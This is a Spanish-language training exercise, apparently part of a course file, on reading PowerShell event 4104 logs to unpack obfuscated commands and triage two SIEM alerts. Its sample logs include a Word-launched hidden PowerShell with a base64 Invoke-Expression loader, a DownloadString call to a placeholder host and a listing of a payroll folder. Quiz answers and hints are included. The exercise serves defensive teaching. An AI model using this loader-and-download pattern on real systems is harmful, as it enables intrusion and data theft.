@@ -1,0 +1,57 @@
+{
+ "hilo": "Sabrás leer qué hizo de verdad un PowerShell ofuscado usando los eventos 4104 y recomponer un script partido.",
+ "mira": "¿Dónde se activa Script Block Logging y en qué registro aparecen después los eventos 4104?",
+ "caso": {
+  "t": "Dos comandos codificados",
+  "intro": "El SIEM marca dos PowerShell con comando codificado en PC-ADM-08. Uno puede ser del equipo de sistemas. Tienes el log de procesos y los eventos 4104 del equipo, tal como llegaron.",
+  "files": [
+   {
+    "name": "procesos.txt",
+    "text": "08:15:02  Padre=C:\\Program Files\\Inventario\\agente.exe  Usuario=SYSTEM\n  powershell.exe -NoProfile -Enc RwBlAHQALQBIAG8AdABGAGkAeAAgAHwAIABFAHgAcABvAHIAdAAtAEMAcwB2ACAA...\n13:22:47  Padre=C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE  Usuario=EJEMPLO\\g.solis\n  powershell.exe -NoP -W Hidden -Enc JABjAD0AJwBLAEUANQBsAGQA..."
+   },
+   {
+    "name": "powershell-operational.txt",
+    "text": "08:15:03  ID 4104  Creating Scriptblock text (1 of 1)  ScriptBlock ID: 11aa  Path:\n  Get-HotFix | Export-Csv C:\\Inv\\parches.csv\n\n13:22:48  ID 4104  Creating Scriptblock text (1 of 1)  ScriptBlock ID: 58c2  Path:\n  $c='KE5ldy1PYmplY3QgTmV0LldlYkNsaWVudCku...'; Invoke-Expression ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($c)))\n\n13:22:48  ID 4104  Creating Scriptblock text (1 of 1)  ScriptBlock ID: 58c3  Path:\n  (New-Object Net.WebClient).DownloadString('http://act.nube-lab.example/i.txt')\n\n13:22:51  ID 4104  Creating Scriptblock text (2 of 2)  ScriptBlock ID: 7d10  Path:\n  inas -Recurse | Select-Object FullName, Length [... recortado]\n\n13:22:51  ID 4104  Creating Scriptblock text (1 of 2)  ScriptBlock ID: 7d10  Path:\n  [recortado ...] whoami; Get-ChildItem C:\\Datos\\nom"
+   }
+  ],
+  "q": [
+   {
+    "q": "¿A qué dominio se conecta el PowerShell lanzado desde Word?",
+    "a": ["act.nube-lab.example", "http://act.nube-lab.example/i.txt", "http://act.nube-lab.example"],
+    "h": "No hace falta descodificar nada. Busca el 4104 donde ya aparece en claro.",
+    "e": "El bloque 58c3 muestra la dirección completa. Es la segunda capa, ya descodificada por el propio PowerShell."
+   },
+   {
+    "q": "Recompón el script partido. ¿Qué carpeta lista? (ruta completa)",
+    "a": ["C:\\Datos\\nominas", "C:\\Datos\\nominas\\"],
+    "h": "Los dos trozos comparten ScriptBlock ID. Colócalos por su número de parte, no por orden de llegada.",
+    "e": "La parte 1 acaba en «C:\\Datos\\nom» y la 2 empieza por «inas». Juntas dan C:\\Datos\\nominas."
+   },
+   {
+    "q": "El bloque 58c2 tiene un texto en Base64 y el 58c3 lo muestra en claro. ¿Por qué hay dos eventos?",
+    "o": [
+     "Porque Word lanzó dos procesos de PowerShell distintos",
+     "Porque el 4104 se escribe una vez al empezar y otra al acabar",
+     "Porque Invoke-Expression compila lo descodificado como un bloque nuevo",
+     "Porque el script era largo y se partió en dos fragmentos"
+    ],
+    "a": ["Porque Invoke-Expression compila lo descodificado como un bloque nuevo"],
+    "h": "Fíjate en que los dos ponen «1 of 1» y tienen un ID distinto.",
+    "e": "El motor registra cada bloque al compilarlo. Cada capa que se quita genera su propio 4104, cada vez más claro."
+   },
+   {
+    "q": "¿Qué haces con los dos avisos?",
+    "o": [
+     "Cierro los dos: usar -Enc es normal en administración",
+     "Escalo los dos: usar -Enc es siempre malicioso",
+     "Escalo el de las 08:15 y cierro el de las 13:22",
+     "Escalo el de las 13:22 y cierro el de las 08:15"
+    ],
+    "a": ["Escalo el de las 13:22 y cierro el de las 08:15"],
+    "h": "Juzga el contenido descodificado y quién lo lanzó, no el parámetro.",
+    "e": "El de las 08:15 exporta la lista de parches desde el agente de inventario. El otro sale de Word, va oculto, descarga texto de Internet y mira las nóminas."
+   }
+  ]
+ },
+ "puente": "Has leído capas y trozos de otro. Ahora activa el registro en tu máquina, lanza tu comando codificado y encuentra el 4104 con el texto en claro."
+}
